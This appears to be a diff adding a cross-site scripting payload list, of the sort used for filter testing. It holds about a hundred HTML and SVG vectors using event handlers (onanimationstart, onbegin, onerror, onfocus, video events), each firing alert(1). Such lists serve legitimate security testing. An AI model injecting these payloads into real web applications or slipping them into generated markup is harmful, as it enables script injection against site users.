+<style>@keyframes x{}</style><menuitem style="animation-name:x" onanimationstart="alert(1)"></menuitem>
+<style>@keyframes x{}</style><option style="animation-name:x" onanimationend="alert(1)"></option>
+<style>@keyframes x{}</style><option style="animation-name:x" onanimationstart="alert(1)"></option>
+<style>@keyframes x{}</style><ruby style="animation-name:x" onanimationend="alert(1)"></ruby>
+<style>@keyframes x{}</style><ruby style="animation-name:x" onanimationstart="alert(1)"></ruby>
+<style>@keyframes x{}</style><strong style="animation-name:x" onanimationend="alert(1)"></strong>
+<style>@keyframes x{}</style><strong style="animation-name:x" onanimationstart="alert(1)"></strong>
+<style>@keyframes x{}</style><thead style="animation-name:x" onanimationend="alert(1)"></thead>
+<style>@keyframes x{}</style><thead style="animation-name:x" onanimationstart="alert(1)"></thead>
+<svg onunload=window.open('javascript:alert(1)')>
+<svg><animate onbegin=alert(1) attributeName=x dur=1s>
+<svg><animate onend=alert(1) attributeName=x dur=1s>
+<svg><animate onrepeat=alert(1) attributeName=x dur=1s repeatCount=2 />
+<svg><animatetransform onbegin=alert(1) attributeName=transform>
+<svg><animatetransform onend=alert(1) attributeName=transform dur=1s>
+<svg><animatetransform onrepeat=alert(1) attributeName=transform repeatCount=2 dur=1s>
+<svg><base onload=alert(1)></base>
+<svg><cite onload=alert(1)></cite>
+<svg><discard onbegin=alert(1)>
+<svg><div onload=alert(1)></div>
+<svg><head onload=alert(1)></head>
+<svg><hgroup onload=alert(1)></hgroup>
+<svg><hr onload=alert(1)></hr>
+<svg><html onload=alert(1)></html>
+<svg><i onload=alert(1)></i>
+<svg><image href=1 onerror=alert(1)>
+<svg><image href=validimage.png onload=alert(1)>
+<svg><ins onload=alert(1)></ins>
+<svg><kbd onload=alert(1)></kbd>
+<svg><keygen onload=alert(1)></keygen>
+<svg><label onload=alert(1)></label>
+<svg><legend onload=alert(1)></legend>
+<svg><li onload=alert(1)></li>
+<svg><listing onload=alert(1)></listing>
+<svg><noembed onload=alert(1)></noembed>
+<svg><path><animateMotion onbegin=alert(1) dur="1s" repeatCount="1">
+<svg><path><animateMotion onend=alert(1) dur=1s repeatCount=1>
+<svg><path><animateMotion onrepeat=alert(1) dur="1s" repeatCount="2">
+<svg><rb onload=alert(1)></rb>
+<svg><set onbegin=alert(1) attributename=x dur=1s>
+<svg><set onend=alert(1) attributename=x dur=1s>
+<svg><set onrepeat=alert(1) attributename=x dur=1s repeatcount=2>
+<svg><spacer onload=alert(1)></spacer>
+<svg><th onload=alert(1)></th>
+<textarea onauxclick=alert(1)>XSS</textarea>
+<textarea onchange=alert(1)>XSS</textarea>
+<textarea oninput=alert(1)>XSS</textarea>
+<textarea onselect=alert(1) autofocus>XSS</textarea>
+<th draggable="true" ondrag="alert(1)">test</th>
+<th draggable="true" ondragend="alert(1)">test</th>
+<th draggable="true" ondragenter="alert(1)">test</th>
+<th draggable="true" ondragleave="alert(1)">test</th>
+<th draggable="true" ondragstart="alert(1)">test</th>
+<th id=x tabindex=1 onfocus=alert(1)></th>
+<th id=x tabindex=1 onfocusin=alert(1)></th>
+<th onbeforecopy="alert(1)" contenteditable>test</th>
+<th onbeforecut="alert(1)" contenteditable>test</th>
+<th onbeforepaste="alert(1)" contenteditable>test</th>
+<th onclick="alert(1)">test</th>
+<th oncontextmenu="alert(1)">test</th>
+<th oncopy="alert(1)" contenteditable>test</th>
+<th oncut="alert(1)" contenteditable>test</th>
+<th ondblclick="alert(1)">test</th>
+<th onkeydown="alert(1)" contenteditable>test</th>
+<th onkeypress="alert(1)" contenteditable>test</th>
+<th onkeyup="alert(1)" contenteditable>test</th>
+<th onmousedown="alert(1)">test</th>
+<th onmouseenter="alert(1)">test</th>
+<th onmouseleave="alert(1)">test</th>
+<th onmousemove="alert(1)">test</th>
+<th onmouseout="alert(1)">test</th>
+<th onmouseover="alert(1)">test</th>
+<th onmouseup="alert(1)">test</th>
+<th onpaste="alert(1)" contenteditable>test</th>
+<thead id=x tabindex=1 onactivate=alert(1)></thead>
+<thead id=x tabindex=1 onbeforeactivate=alert(1)></thead>
+<thead id=x tabindex=1 onbeforedeactivate=alert(1)></thead><input autofocus>
+<thead id=x tabindex=1 ondeactivate=alert(1)></thead><input id=y autofocus>
+<thead onblur=alert(1) tabindex=1 id=x></thead><input autofocus>
+<thead onfocusout=alert(1) tabindex=1 id=x></thead><input autofocus>
+<video autoplay controls onpause=alert(1)><source src="validvideo.mp4" type="video/mp4"></video>
+<video autoplay controls onseeked=alert(1)><source src="validvideo.mp4" type="video/mp4"></video>
+<video autoplay controls onseeking=alert(1)><source src="validvideo.mp4" type="video/mp4"></video>
+<video autoplay controls onvolumechange=alert(1)><source src="validvideo.mp4" type="video/mp4"></video>
+<video autoplay controls onwaiting=alert(1)><source src="validvideo.mp4" type=video/mp4></video>
+<video autoplay onloadedmetadata=alert(1)> <source src="validvideo.mp4" type="video/mp4"></video>
+<video autoplay onplay=alert(1)><source src="validvideo.mp4" type="video/mp4"></video>
+<video autoplay onplaying=alert(1)><source src="validvideo.mp4" type="video/mp4"></video>
+<video controls autoplay onended=alert(1)><source src="validvideo.mp4" type="video/mp4"></video>
+<video controls autoplay ontimeupdate=alert(1)><source src="validvideo.mp4" type="video/mp4"></video>
+<video oncanplay=alert(1)><source src="validvideo.mp4" type="video/mp4"></video>
+<video oncanplaythrough=alert(1)><source src="validvideo.mp4" type="video/mp4"></video>
+<video onloadeddata=alert(1)><source src="validvideo.mp4" type="video/mp4"></video>
+<video src/onerror=alert(1)>
+<video><source onerror=alert(1) src=1></video>
